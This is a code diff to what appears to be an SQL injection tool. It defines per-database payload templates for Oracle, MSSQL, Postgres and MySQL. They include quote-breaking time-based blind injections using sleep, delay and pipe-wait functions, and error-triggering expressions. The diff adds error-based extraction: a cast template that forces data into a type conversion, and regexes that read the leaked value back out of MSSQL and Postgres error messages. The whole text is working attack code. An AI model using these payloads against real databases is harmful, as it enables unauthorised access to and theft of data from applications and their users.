@@ -14,6 +14,8 @@ class Dialect:
     error_expr: str
     comment: str
     time_tmpl: str
+    error_cast: str | None
+    leak_re: str | None
 
     def concat(self, *parts: str) -> str:
         it = iter(parts)
@@ -33,6 +35,8 @@ ORACLE = Dialect(
     error_expr="TO_CHAR(1/0)",
     comment="--",
     time_tmpl="'||(SELECT CASE WHEN ({cond}) THEN dbms_pipe.receive_message(('a'),{n}) ELSE NULL END FROM dual)",
+    error_cast=None,
+    leak_re=None,
 )
 
 MSSQL = Dialect(
@@ -45,6 +49,8 @@ MSSQL = Dialect(
     error_expr="CAST(1/0 AS VARCHAR)",
     comment="--",
     time_tmpl="';IF ({cond}) WAITFOR DELAY '0:0:{n}'",
+    error_cast="CAST(({expr}) AS int)",
+    leak_re=r"converting the \w+ value '([^']*)' to data type",
 )
 
 POSTGRES = Dialect(
@@ -57,6 +63,8 @@ POSTGRES = Dialect(
     error_expr="CAST(1/0 AS TEXT)",
     comment="--",
     time_tmpl="';SELECT CASE WHEN ({cond}) THEN pg_sleep({n}) ELSE pg_sleep(0) END",
+    error_cast="CAST(({expr}) AS int)",
+    leak_re=r'invalid input syntax for type \w+: "([^"]*)"',
 )
 
 MYSQL = Dialect(
@@ -69,6 +77,8 @@ MYSQL = Dialect(
     error_expr="(SELECT 1 UNION SELECT 2)",
     comment="-- ",
     time_tmpl="' AND IF(({cond}),SLEEP({n}),0)",
+    error_cast=None,
+    leak_re=None,
 )
 
 BY_NAME = {d.name: d for d in (ORACLE, MSSQL, POSTGRES, MYSQL)}
